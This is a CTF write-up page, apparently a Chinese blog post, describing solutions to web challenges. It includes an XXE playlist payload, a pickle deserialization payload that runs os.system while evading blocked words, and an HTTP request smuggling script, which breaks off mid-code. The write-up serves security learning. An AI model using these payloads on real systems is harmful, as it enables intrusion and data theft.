@@ -1,0 +1,370 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no"><title>Week 4 · Web | Writeups</title><meta name="keywords" content="CTF,Writeup"><meta name="author" content="Nighting-plus"><meta name="copyright" content="Nighting-plus"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#f7f9fe"><meta name="mobile-web-app-capable" content="yes"><meta name="apple-touch-fullscreen" content="yes"><meta name="apple-mobile-web-app-title" content="Week 4 · Web"><meta name="application-name" content="Week 4 · Web"><meta name="apple-mobile-web-app-capable" content="yes"><meta name="apple-mobile-web-app-status-bar-style" content="#f7f9fe"><meta property="og:type" content="article"><meta property="og:title" content="Week 4 · Web"><meta property="og:url" content="https://nighting-plus.github.io/Writeup/spark-ctf/week4/index.html"><meta property="og:site_name" content="Writeups"><meta property="og:description" content="Web 5 题：Moc OS、nostalgia、FLAG 怪盗团·四、空城计、管理员-pro。"><meta property="og:locale" content="zh-CN"><meta property="og:image" content="https://nighting-plus.github.io/Writeup/img/cover/week4.svg"><meta property="article:author" content="Nighting-plus"><meta property="article:tag" content="[&quot;CTF&quot;,&quot;Writeups&quot;,&quot;Web Security&quot;,&quot;Pwn&quot;]"><meta name="twitter:card" content="summary"><meta name="twitter:image" content="https://nighting-plus.github.io/Writeup/img/cover/week4.svg"><meta name="description" content="Web 5 题：Moc OS、nostalgia、FLAG 怪盗团·四、空城计、管理员-pro。"><link rel="shortcut icon" href="/Writeup/img/favicon.svg"><link rel="canonical" href="https://nighting-plus.github.io/Writeup/spark-ctf/week4/"><link rel="preconnect" href="//cdn.cbd.int"/><meta name="google-site-verification" content="xxx"/><meta name="baidu-site-verification" content="code-xxx"/><meta name="msvalidate.01" content="xxx"/><link rel="stylesheet" href="/Writeup/css/index.css"><link rel="stylesheet" href="https://cdn.cbd.int/node-snackbar@0.1.16/dist/snackbar.min.css" media="print" onload="this.media='all'"><link rel="stylesheet" href="https://cdn.cbd.int/@fancyapps/ui@6.1.6/dist/fancybox/fancybox.css" media="print" onload="this.media='all'"><script>const GLOBAL_CONFIG = {
+  linkPageTop: undefined,
+  peoplecanvas: undefined,
+  postHeadAiDescription: {"enable":true,"gptName":"AnZhiYu","mode":"local","switchBtn":false,"btnLink":"https://afdian.net/item/886a79d4db6711eda42a52540025c377","randomNum":3,"basicWordCount":1000,"key":"xxxx","Referer":"https://xx.xx/"},
+  diytitle: {"enable":true,"leaveTitle":"w(ﾟДﾟ)w 不要走！再看看嘛！","backTitle":"♪(^∇^*)欢迎肥来！"},
+  LA51: undefined,
+  greetingBox: undefined,
+  twikooEnvId: '',
+  commentBarrageConfig:undefined,
+  music_page_default: "nav_music",
+  root: '/Writeup/',
+  preloader: {"source":2},
+  friends_vue_info: undefined,
+  navMusic: true,
+  mainTone: undefined,
+  authorStatus: {"skills":["CTF / Writeup","Web / Pwn / Reverse","GitHub: Nighting-plus"]},
+  algolia: undefined,
+  localSearch: {"path":"/Writeup/search.json","preload":true,"languages":{"hits_empty":"找不到您查询的内容：${query}"}},
+  translate: {"defaultEncoding":2,"translateDelay":0,"msgToTraditionalChinese":"繁","msgToSimplifiedChinese":"简","rightMenuMsgToTraditionalChinese":"转为繁体","rightMenuMsgToSimplifiedChinese":"转为简体"},
+  noticeOutdate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":420},
+  copy: {
+    success: '复制成功',
+    error: '复制错误',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    simplehomepage: true,
+    post: false
+  },
+  runtime: '天',
+  date_suffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: {"copy":true,"copyrightEbable":false,"limitCount":50,"languages":{"author":"作者: Nighting-plus","link":"链接: ","source":"来源: Writeups","info":"著作权归作者所有。商业转载请联系作者获得授权，非商业转载请注明出处。","copySuccess":"复制成功，复制和转载请标注本文地址"}},
+  lightbox: 'fancybox',
+  Snackbar: {"chs_to_cht":"你已切换为繁体","cht_to_chs":"你已切换为简体","day_to_night":"你已切换为深色模式","night_to_day":"你已切换为浅色模式","bgLight":"#425AEF","bgDark":"#1f1f1f","position":"top-center"},
+  source: {
+    justifiedGallery: {
+      js: 'https://cdn.cbd.int/flickr-justified-gallery@2.2.0/dist/fjGallery.min.js',
+      css: 'https://cdn.cbd.int/flickr-justified-gallery@2.2.0/dist/fjGallery.css'
+    }
+  },
+  isPhotoFigcaption: false,
+  islazyload: true,
+  isAnchor: false,
+  shortcutKey: undefined,
+  autoDarkmode: true
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  configTitle: 'Writeups',
+  title: 'Week 4 · Web',
+  postAI: '',
+  pageFillDescription: 'Web, Moc OS, nostalgia, FLAG 怪盗团·四, 空城计, 还有谁想当管理员-pro访问链接纯前端就是一个壳和我们要做的没关系虽然存在本地的只是可以在前端发现后面端口发现后端信息利用漏洞这是这个版本的的漏洞可以用包含本地文件来写入那就直接写入木马转义太烦了访问成功在环境变量里读题提供了一个上传文件的功能那么这里大概率就是解题的关键了然后发现可以导入文件那就试试还有一个就是电子书库暴露了线索内网出来了攻击导入文件导入后读取成功读到环境变量里面就有怪盗团四读题分为两个板块和反序列化也就是两步解决模板注入输入即可因为代码是直接拼接拿到密钥生成安全的反序列化代码借助需要注意的是要绕过很多禁用词还必须从里面拿反序列化成功后读取即可逆天空城计提示提示说要扫目录那就直接扫看到有开启模式直接会被网关拦截那就试试走私响应字节数开启调试模式多了一个应该是我塞了没写的原因登录添加白名单表示所有的来源同样的走私方法换成即可然后用登录进入后台图片上传读源码能上传图片这说明可能可以任意文件读取读取探测成功证明可行读取环境变量需要编码否则会解析失败得知要读读完后读读完后读发现然后发现位置这几步上传的文件差不多如下只需改一下路径就行获取密钥密钥签名伪造更新金额然后就能很愉快地发现被耍了但查看页面源码可以发现给了一个文件的地址读取它拿到还有谁想当管理员登录并买到源码显然一张券是买不到的请求头里面也没有不能伪造这个那么可以试试并发成功已用过直接拿到后面审计源码可以发现还是走私漏洞转发按而读取按优先内网请求打往即可',
+  isPost: true,
+  isHome: false,
+  isHighlightShrink: false,
+  isToc: true,
+  postUpdate: '2026-12-14 16:24:32',
+  postMainColor: '',
+}</script><noscript><style type="text/css">
+  #nav {
+    opacity: 1
+  }
+  .justified-gallery img {
+    opacity: 1
+  }
+
+  #recent-posts time,
+  #post-meta time {
+    display: inline !important
+  }
+</style></noscript><script>(win=>{
+      win.saveToLocal = {
+        set: (key, value, ttl) => {
+          if (ttl === 0) return
+          const now = Date.now()
+          const expiry = now + ttl * 86400000
+          const item = {
+            value,
+            expiry
+          }
+          localStorage.setItem(key, JSON.stringify(item))
+        },
+      
+        get: key => {
+          const itemStr = localStorage.getItem(key)
+      
+          if (!itemStr) {
+            return undefined
+          }
+          const item = JSON.parse(itemStr)
+          const now = Date.now()
+      
+          if (now > item.expiry) {
+            localStorage.removeItem(key)
+            return undefined
+          }
+          return item.value
+        }
+      }
+    
+      win.getScript = (url, attr = {}) => new Promise((resolve, reject) => {
+        const script = document.createElement('script')
+        script.src = url
+        script.async = true
+        script.onerror = reject
+        script.onload = script.onreadystatechange = function() {
+          const loadState = this.readyState
+          if (loadState && loadState !== 'loaded' && loadState !== 'complete') return
+          script.onload = script.onreadystatechange = null
+          resolve()
+        }
+
+        Object.keys(attr).forEach(key => {
+          script.setAttribute(key, attr[key])
+        })
+
+        document.head.appendChild(script)
+      })
+    
+      win.getCSS = (url, id = false) => new Promise((resolve, reject) => {
+        const link = document.createElement('link')
+        link.rel = 'stylesheet'
+        link.href = url
+        if (id) link.id = id
+        link.onerror = reject
+        link.onload = link.onreadystatechange = function() {
+          const loadState = this.readyState
+          if (loadState && loadState !== 'loaded' && loadState !== 'complete') return
+          link.onload = link.onreadystatechange = null
+          resolve()
+        }
+        document.head.appendChild(link)
+      })
+    
+      win.activateDarkMode = () => {
+        document.documentElement.setAttribute('data-theme', 'dark')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#18171d')
+        }
+      }
+      win.activateLightMode = () => {
+        document.documentElement.setAttribute('data-theme', 'light')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#f7f9fe')
+        }
+      }
+      const t = saveToLocal.get('theme')
+    
+          const isDarkMode = window.matchMedia('(prefers-color-scheme: dark)').matches
+          const isLightMode = window.matchMedia('(prefers-color-scheme: light)').matches
+          const isNotSpecified = window.matchMedia('(prefers-color-scheme: no-preference)').matches
+          const hasNoSupport = !isDarkMode && !isLightMode && !isNotSpecified
+
+          if (t === undefined) {
+            if (isLightMode) activateLightMode()
+            else if (isDarkMode) activateDarkMode()
+            else if (isNotSpecified || hasNoSupport) {
+              const now = new Date()
+              const hour = now.getHours()
+              const isNight = hour <= 6 || hour >= 18
+              isNight ? activateDarkMode() : activateLightMode()
+            }
+            window.matchMedia('(prefers-color-scheme: dark)').addListener(e => {
+              if (saveToLocal.get('theme') === undefined) {
+                e.matches ? activateDarkMode() : activateLightMode()
+              }
+            })
+          } else if (t === 'light') activateLightMode()
+          else activateDarkMode()
+        
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        if (asideStatus === 'hide') {
+          document.documentElement.classList.add('hide-aside')
+        } else {
+          document.documentElement.classList.remove('hide-aside')
+        }
+      }
+    
+      const detectApple = () => {
+        if(/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)){
+          document.documentElement.classList.add('apple')
+        }
+      }
+      detectApple()
+    })(window)</script><link rel="stylesheet" href="/Writeup/css/anzhiyu-final.css"><meta name="generator" content="Hexo 8.1.2"></head><body data-type="anzhiyu"><div id="web_bg"></div><div id="an_music_bg"></div><link rel="stylesheet" href="https://cdn.cbd.int/anzhiyu-theme-static@1.1.10/progress_bar/progress_bar.css"/><script async="async" src="https://cdn.cbd.int/pace-js@1.2.4/pace.min.js" data-pace-options="{ &quot;restartOnRequestAfter&quot;:false,&quot;eventLag&quot;:false}"></script><div class="post" id="body-wrap"><header class="post-bg" id="page-header"><nav id="nav"><div id="nav-group"><span id="blog_name"><a id="site-name" href="/Writeup/" accesskey="h"><div class="title">Writeups</div><i class="anzhiyufont anzhiyu-icon-house-chimney"></i></a></span><div class="mask-name-container"><div id="name-container"><a id="page-name" href="javascript:anzhiyu.scrollToDest(0, 500)">PAGE_NAME</a></div></div><div id="menus"><div class="menus_items"><div class="menus_item"><a class="site-page faa-parent animated-hover" href="/Writeup/"><span> 首页</span></a></div><div class="menus_item"><a class="site-page faa-parent animated-hover" href="/Writeup/archives/"><span> 隧道</span></a></div><div class="menus_item"><a class="site-page faa-parent animated-hover" href="/Writeup/categories/"><span> 分类</span></a></div><div class="menus_item"><a class="site-page faa-parent animated-hover" href="/Writeup/tags/"><span> 标签</span></a></div><div class="menus_item"><a class="site-page faa-parent animated-hover" href="/Writeup/spark-ctf/"><span> Spark CTF</span></a></div></div></div><div id="nav-right"><div class="nav-button" id="randomPost_button"><a class="site-page" onclick="toRandomPost()" title="随机前往一个文章" href="javascript:void(0);"><i class="anzhiyufont anzhiyu-icon-dice"></i></a></div><div class="nav-button" id="search-button"><a class="site-page social-icon search" href="javascript:void(0);" title="搜索🔍" accesskey="s"><i class="anzhiyufont anzhiyu-icon-magnifying-glass"></i><span> 搜索</span></a></div><input id="center-console" type="checkbox"/><label class="widget" for="center-console" title="中控台" onclick="anzhiyu.switchConsole();"><i class="left"></i><i class="widget center"></i><i class="widget right"></i></label><div id="console"><div class="console-card-group-reward"><ul class="reward-all console-card"><li class="reward-item"><a href="https://npm.elemecdn.com/anzhiyu-blog@1.1.6/img/post/common/qrcode-weichat.png" target="_blank"><img class="post-qr-code-img" alt="微信" src="https://npm.elemecdn.com/anzhiyu-blog@1.1.6/img/post/common/qrcode-weichat.png"/></a><div class="post-qr-code-desc">微信</div></li><li class="reward-item"><a href="https://npm.elemecdn.com/anzhiyu-blog@1.1.6/img/post/common/qrcode-alipay.png" target="_blank"><img class="post-qr-code-img" alt="支付宝" src="https://npm.elemecdn.com/anzhiyu-blog@1.1.6/img/post/common/qrcode-alipay.png"/></a><div class="post-qr-code-desc">支付宝</div></li></ul></div><div class="console-card-group"><div class="console-card-group-left"><div class="console-card" id="card-newest-comments"><div class="card-content"><div class="author-content-item-tips">互动</div><span class="author-content-item-title"> 最新评论</span></div><div class="aside-list"><span>正在加载中...</span></div></div></div><div class="console-card-group-right"><div class="console-card tags"><div class="card-content"><div class="author-content-item-tips">兴趣点</div><span class="author-content-item-title">寻找你感兴趣的领域</span><div class="card-tags"><div class="item-headline"></div><div class="card-tag-cloud"><a href="/Writeup/tags/CTF/" style="font-size: 1.05rem;">CTF<sup>4</sup></a><a href="/Writeup/tags/Writeup/" style="font-size: 1.05rem;">Writeup<sup>4</sup></a></div></div><hr/></div></div><div class="console-card history"><div class="item-headline"><i class="anzhiyufont anzhiyu-icon-box-archiv"></i><span>文章</span></div><div class="card-archives"><div class="item-headline"><i class="anzhiyufont anzhiyu-icon-archive"></i><span>归档</span></div><ul class="card-archive-list"><li class="card-archive-list-item"><a class="card-archive-list-link" href="/Writeup/archives/2026/11/"><span class="card-archive-list-date">十一月 2026</span><div class="card-archive-list-count-group"><span class="card-archive-list-count">1</span><span>篇</span></div></a></li><li class="card-archive-list-item"><a class="card-archive-list-link" href="/Writeup/archives/2026/10/"><span class="card-archive-list-date">十月 2026</span><div class="card-archive-list-count-group"><span class="card-archive-list-count">3</span><span>篇</span></div></a></li></ul></div><hr/></div></div></div><div class="button-group"><div class="console-btn-item"><a class="darkmode_switchbutton" title="显示模式切换" href="javascript:void(0);"><i class="anzhiyufont anzhiyu-icon-moon"></i></a></div><div class="console-btn-item" id="consoleHideAside" onclick="anzhiyu.hideAsideBtn()" title="边栏显示控制"><a class="asideSwitch"><i class="anzhiyufont anzhiyu-icon-arrows-left-right"></i></a></div><div class="console-btn-item" id="consoleMusic" onclick="anzhiyu.musicToggle()" title="音乐开关"><a class="music-switch"><i class="anzhiyufont anzhiyu-icon-music"></i></a></div></div><div class="console-mask" onclick="anzhiyu.hideConsole()" href="javascript:void(0);"></div></div><div class="nav-button" id="nav-totop"><a class="totopbtn" href="javascript:void(0);"><i class="anzhiyufont anzhiyu-icon-arrow-up"></i><span id="percent" onclick="anzhiyu.scrollToDest(0,500)">0</span></a></div><div id="toggle-menu"><a class="site-page" href="javascript:void(0);" title="切换"><i class="anzhiyufont anzhiyu-icon-bars"></i></a></div></div></div></nav><div id="post-info"><div id="post-firstinfo"><div class="meta-firstline"><a class="post-meta-original">原创</a><span class="post-meta-categories"><span class="post-meta-separator"></span><i class="anzhiyufont anzhiyu-icon-inbox post-meta-icon"></i><a class="post-meta-categories" href="/Writeup/categories/Spark-CTF/" itemprop="url">Spark CTF</a></span><span class="article-meta tags"><a class="article-meta__tags" href="/Writeup/tags/CTF/" tabindex="-1" itemprop="url"> <span> <i class="anzhiyufont anzhiyu-icon-hashtag"></i>CTF</span></a><a class="article-meta__tags" href="/Writeup/tags/Writeup/" tabindex="-1" itemprop="url"> <span> <i class="anzhiyufont anzhiyu-icon-hashtag"></i>Writeup</span></a></span></div></div><h1 class="post-title" itemprop="name headline">Week 4 · Web</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="anzhiyufont anzhiyu-icon-calendar-days post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" itemprop="dateCreated datePublished" datetime="2026-11-03T15:32:59.000Z" title="发表于 2026-11-03 23:32:59">2026-11-03</time><span class="post-meta-separator"></span><i class="anzhiyufont anzhiyu-icon-history post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" itemprop="dateCreated datePublished" datetime="2026-12-14T08:24:32.865Z" title="更新于 2026-12-14 16:24:32">2026-12-14</time></span></div><div class="meta-secondline"><span class="post-meta-separator"></span><span class="post-meta-wordcount"><i class="anzhiyufont anzhiyu-icon-file-word post-meta-icon" title="文章字数"></i><span class="post-meta-label" title="文章字数">字数总计:</span><span class="word-count" title="文章字数">0</span><span class="post-meta-separator"></span><i class="anzhiyufont anzhiyu-icon-clock post-meta-icon" title="阅读时长"></i><span class="post-meta-label" title="阅读时长">阅读时长:</span><span>1分钟</span></span></div></div></div><section class="main-hero-waves-area waves-area"><svg class="waves-svg" xmlns="http://www.w3.org/2000/svg" xlink="http://www.w3.org/1999/xlink" viewBox="0 24 150 28" preserveAspectRatio="none" shape-rendering="auto"><defs><path id="gentle-wave" d="M -160 44 c 30 0 58 -18 88 -18 s 58 18 88 18 s 58 -18 88 -18 s 58 18 88 18 v 44 h -352 Z"></path></defs><g class="parallax"><use href="#gentle-wave" x="48" y="0"></use><use href="#gentle-wave" x="48" y="3"></use><use href="#gentle-wave" x="48" y="5"></use><use href="#gentle-wave" x="48" y="7"></use></g></svg></section><div id="post-top-cover"><img class="nolazyload" id="post-top-bg" src="/Writeup/img/cover/week4.svg"></div></header><main id="blog-container"><div class="layout" id="content-inner"><div id="post"><article class="post-content" id="article-container" itemscope itemtype="https://nighting-plus.github.io/Writeup/spark-ctf/week4/"><header><a class="post-meta-categories" href="/Writeup/categories/Spark-CTF/" itemprop="url">Spark CTF</a><a href="/Writeup/tags/CTF/" tabindex="-1" itemprop="url">CTF</a><a href="/Writeup/tags/Writeup/" tabindex="-1" itemprop="url">Writeup</a><h1 id="CrawlerTitle" itemprop="name headline">Week 4 · Web</h1><span itemprop="author" itemscope itemtype="http://schema.org/Person">Nighting-plus</span><time itemprop="dateCreated datePublished" datetime="2026-11-03T15:32:59.000Z" title="发表于 2026-11-03 23:32:59">2026-11-03</time><time itemprop="dateCreated datePublished" datetime="2026-12-14T08:24:32.865Z" title="更新于 2026-12-14 16:24:32">2026-12-14</time></header><h2 id="Web"><a href="#Web" class="headerlink" title="Web"></a>Web</h2><h3 id="Moc-OS"><a href="#Moc-OS" class="headerlink" title="Moc OS"></a>Moc OS</h3><ol>
+<li>访问链接<br>纯前端就是一个壳，和我们要做的没关系（虽然存在本地的XXS），只是可以在前端发现后面端口&#x2F;public&#x2F;api&#x2F;desktop，&#x2F;public发现后端信息<br><img src= "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" onerror="this.onerror=null,this.src=&quot;/img/404.jpg&quot;" data-lazy-src="/Writeup/spark-ctf/images/2026-11-03-23-45-02.png"></li>
+<li>利用LFI漏洞<br>这是这个版本的thinkphp的漏洞，可以用lang包含本地文件来写入webshell，那就直接写入木马<br><img src= "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" onerror="this.onerror=null,this.src=&quot;/img/404.jpg&quot;" data-lazy-src="/Writeup/spark-ctf/images/2026-11-03-23-54-31.png"><br>（url转义太烦了wk）</li>
+<li>访问webshell<br><img src= "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" onerror="this.onerror=null,this.src=&quot;/img/404.jpg&quot;" data-lazy-src="/Writeup/spark-ctf/images/2026-11-04-00-02-31.png"><br>成功，flag在环境变量里<br><img src= "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" onerror="this.onerror=null,this.src=&quot;/img/404.jpg&quot;" data-lazy-src="/Writeup/spark-ctf/images/2026-11-04-00-04-14.png"></li>
+</ol>
+<h3 id="nostalgia"><a href="#nostalgia" class="headerlink" title="nostalgia"></a>nostalgia</h3><ol>
+<li><p>读题<br>提供了一个上传文件的功能，那么这里大概率就是解题的关键了。然后发现可以导入xml文件，那就试试xxe。还有一个就是电子书库暴露了线索<br><img src= "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" onerror="this.onerror=null,this.src=&quot;/img/404.jpg&quot;" data-lazy-src="/Writeup/spark-ctf/images/2026-11-06-00-58-01.png"><br>内网出来了<br>2，xxe攻击<br>导入文件</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><code class="hljs plaintext">&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;<br>&lt;!DOCTYPE playlist [<br>&lt;!ENTITY xxe SYSTEM &quot;http://0.0.0.0/actuator/env&quot;&gt;<br>]&gt;<br>&lt;!-- SparkMP3 Playlist --&gt;<br>&lt;playlist version=&quot;2&quot; generated=&quot;2026-10-22T09:00:00Z&quot; device=&quot;MP3-P111511&quot;&gt;<br>  &lt;track&gt;<br> &lt;title&gt;flag&lt;/title&gt;<br> &lt;artist&gt;Unknown Artist&lt;/artist&gt;<br> &lt;album&gt;TF Card&lt;/album&gt;<br> &lt;path&gt;&amp;xxe;&lt;/path&gt;<br> &lt;duration&gt;11&lt;/duration&gt;<br> &lt;bytes&gt;45072&lt;/bytes&gt;<br>  &lt;/track&gt;<br>&lt;/playlist&gt;<br></code></pre></td></tr></table></figure>
+<p>导入后读取，成功读到环境变量<br><img src= "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" onerror="this.onerror=null,this.src=&quot;/img/404.jpg&quot;" data-lazy-src="/Writeup/spark-ctf/images/2026-11-06-01-02-47.png"><br>里面就有flag</p>
+</li>
+</ol>
+<h3 id="FLAG-怪盗团·四"><a href="#FLAG-怪盗团·四" class="headerlink" title="FLAG 怪盗团·四"></a>FLAG 怪盗团·四</h3><ol>
+<li><p>读题<br>分为两个板块。Format String和Pickle反序列化，也就是两步解决</p>
+</li>
+<li><p>模板注入<br>输入{config.<strong>dict</strong>}即可（因为代码是直接拼接）<br><img src= "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" onerror="this.onerror=null,this.src=&quot;/img/404.jpg&quot;" data-lazy-src="/Writeup/spark-ctf/images/2026-11-07-00-45-09.png"><br>拿到密钥</p>
+</li>
+<li><p>生成“安全”的反序列化代码<br>借助python。需要注意的是要绕过很多禁用词，还必须从builtins里面拿</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><code class="hljs Python"><span class="hljs-keyword">import</span> base64<br><span class="hljs-keyword">import</span> pickle<br><br><span class="hljs-keyword">def</span> <span class="hljs-title function_">build_payload</span>(<span class="hljs-params">cmd: <span class="hljs-built_in">str</span></span>) -&gt; <span class="hljs-built_in">bytes</span>:<br> <span class="hljs-keyword">return</span> (<br>     <span class="hljs-string">b&quot;cbuiltins\nglobals\n)R&quot;</span> <span class="hljs-string">b&quot;p0\n&quot;</span>                     <br>     <span class="hljs-string">b&quot;cbuiltins\ngetattr\n&quot;</span> <span class="hljs-string">b&quot;h\x00&quot;</span> <span class="hljs-string">b&quot;S&#x27;__getitem__&#x27;\n\x86R&quot;</span> <span class="hljs-string">b&quot;p1\n&quot;</span> <br>     <span class="hljs-string">b&quot;S&#x27;__builtins__&#x27;\n\x85R&quot;</span> <span class="hljs-string">b&quot;p2\n&quot;</span>                     <br>     <span class="hljs-string">b&quot;cbuiltins\ngetattr\n&quot;</span> <span class="hljs-string">b&quot;h\x02&quot;</span> <span class="hljs-string">b&quot;S&#x27;__import__&#x27;\n\x86R&quot;</span> <span class="hljs-string">b&quot;p3\n&quot;</span> <br>     <span class="hljs-string">b&quot;S&#x27;os&#x27;\n\x85R&quot;</span> <span class="hljs-string">b&quot;p4\n&quot;</span>                     <br>     <span class="hljs-string">b&quot;cbuiltins\ngetattr\n&quot;</span> <span class="hljs-string">b&quot;h\x04&quot;</span> <span class="hljs-string">b&quot;S&#x27;system&#x27;\n\x86R&quot;</span> <span class="hljs-string">b&quot;p5\n&quot;</span> <br>     + <span class="hljs-string">b&quot;S&#x27;&quot;</span> + cmd.encode() + <span class="hljs-string">b&quot;&#x27;\n\x85R&quot;</span>                 <br>     <span class="hljs-string">b&quot;.&quot;</span><br> )<br><br>CMD = <span class="hljs-string">&quot;mkdir -p static &amp;&amp; /readflag &gt; static/f.txt&quot;</span><br><br><span class="hljs-keyword">def</span> <span class="hljs-title function_">main</span>():<br> payload = build_payload(CMD)<br> b64 = base64.b64encode(payload).decode()<br> <span class="hljs-built_in">print</span>(b64)<br><br><span class="hljs-keyword">if</span> __name__ == <span class="hljs-string">&quot;__main__&quot;</span>:<br> main()<br></code></pre></td></tr></table></figure>
+<p>反序列化成功后读取f.txt即可<br><img src= "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" onerror="this.onerror=null,this.src=&quot;/img/404.jpg&quot;" data-lazy-src="/Writeup/spark-ctf/images/2026-11-07-01-13-38.png"><br>逆天flag（）</p>
+</li>
+</ol>
+<h3 id="空城计"><a href="#空城计" class="headerlink" title="空城计"></a>空城计</h3><ol>
+<li><p>提示<br>提示说要扫目录，那就直接扫<br><img src= "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" onerror="this.onerror=null,this.src=&quot;/img/404.jpg&quot;" data-lazy-src="/Writeup/spark-ctf/images/2026-11-07-11-51-50.png"><br>看到有&#x2F;swagger</p>
+</li>
+<li><p>开启debug模式<br>直接&#x2F;debug&#x2F;start会被网关拦截，那就试试走私。</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><code class="hljs Python"><span class="hljs-keyword">import</span> socket, time<br><br>HOST = <span class="hljs-string">&quot;example.com&quot;</span><br>PORT = <span class="hljs-number">47917</span><br><br><span class="hljs-keyword">def</span> <span class="hljs-title function_">send_raw</span>(<span class="hljs-params">raw: <span class="hljs-built_in">bytes</span>, second: <span class="hljs-built_in">bytes</span> = <span class="hljs-string">b&quot;&quot;</span></span>) -&gt; <span class="hljs-built_in">bytes</span>:<br> s = socket.create_connection((HOST, PORT), timeout=<span class="hljs-number">10</span>)<br> s.sendall(raw)<br> <span class="hljs-keyword">if</span> second:<br>     time.sleep(<span class="hljs-number">0.5</span>)<br>     s.sendall(second)<br> data = <span class="hljs-string">b&quot;&quot;</span><br> s.settimeout(<span class="hljs-number">3</span>)<br> <span class="hljs-keyword">while</span> <span class="hljs-literal">True</span>:<br>     <span class="hljs-keyword">try</span>:<br>         chunk = s.recv(<span class="hljs-number">65536</span>)<br>     <span class="hljs-keyword">except</span> socket.timeout:<br>         <span class="hljs-keyword">break</span><br>     <span class="hljs-keyword">if</span> <span class="hljs-keyword">not</span> chunk:<br>         <span class="hljs-keyword">break</span><br>     data += chunk<br> s.close()<br> <span class="hljs-keyword">return</span> data<br><br><span class="hljs-keyword">def</span> <span class="hljs-title function_">show</span>(<span class="hljs-params">name, data: <span class="hljs-built_in">bytes</span></span>):<br> <span class="hljs-built_in">print</span>(<span class="hljs-string">&quot;=&quot;</span> * <span class="hljs-number">60</span>)<br> <span class="hljs-built_in">print</span>(<span class="hljs-string">f&quot;[<span class="hljs-subst">&#123;name&#125;</span>] 响应字节数: <span class="hljs-subst">&#123;<span class="hljs-built_in">len</span>(data)&#125;</span>&quot;</span>)<br> <span class="hljs-built_in">print</span>(data.decode(<span class="hljs-string">&quot;utf-8&quot;</span>, errors=<span class="hljs-string">&quot;replace&quot;</span>)[:<span class="hljs-number">3000</span>])<br><br><span class="hljs-keyword">def</span> <span class="hljs-title function_">smuggle</span>(<span class="hljs-params">req_line: <span class="hljs-built_in">str</span>, body: <span class="hljs-built_in">bytes</span> = <span class="hljs-string">b&quot;&#123;&#125;&quot;</span>, extra_headers: <span class="hljs-built_in">bytes</span> = <span class="hljs-string">b&quot;&quot;</span>, auth: <span class="hljs-built_in">str</span> = <span class="hljs-string">&quot;&quot;</span></span>):<br> extra = <span class="hljs-string">b&quot;&quot;</span><br> smug_inner = (<br>     <span class="hljs-string">b&quot;0\r\n\r\n&quot;</span>                <br>     + req_line.encode() + <span class="hljs-string">b&quot;\r\n&quot;</span><br>     + <span class="hljs-string">f&quot;Host: <span class="hljs-subst">&#123;HOST&#125;</span>:<span class="hljs-subst">&#123;PORT&#125;</span>\r\n&quot;</span>.encode()<br>     + extra<br>     + extra_headers<br>     + <span class="hljs-string">b&quot;\r\n&quot;</span><br>     + body<br> )<br> outer = (<br>     <span class="hljs-string">b&quot;POST /api/projects HTTP/1.1\r\n&quot;</span><br>     + <span class="hljs-string">f&quot;Host: <span class="hljs-subst">&#123;HOST&#125;</span>:<span class="hljs-subst">&#123;PORT&#125;</span>\r\n&quot;</span>.encode()<br>     + <span class="hljs-string">b&quot;Content-Type: application/json\r\n&quot;</span><br>     + <span class="hljs-string">f&quot;Content-Length: <span class="hljs-subst">&#123;<span class="hljs-built_in">len</span>(smug_inner)&#125;</span>\r\n&quot;</span>.encode()<br>     + <span class="hljs-string">b&quot;Transfer-Encoding: chunked\r\n&quot;</span><br>     + <span class="hljs-string">b&quot;\r\n&quot;</span><br>     + smug_inner<br> )<br> second = (<br>     <span class="hljs-string">b&quot;GET /api/projects HTTP/1.1\r\n&quot;</span>  <br>     + <span class="hljs-string">f&quot;Host: <span class="hljs-subst">&#123;HOST&#125;</span>:<span class="hljs-subst">&#123;PORT&#125;</span>\r\n&quot;</span>.encode()<br>     + <span class="hljs-string">b&quot;Connection: close\r\n\r\n&quot;</span><br> )<br> <span class="hljs-keyword">return</span> send_raw(outer, second)<br><br><span class="hljs-keyword">if</span> __name__ == <span class="hljs-string">&quot;__main__&quot;</span>:<br> show(<span 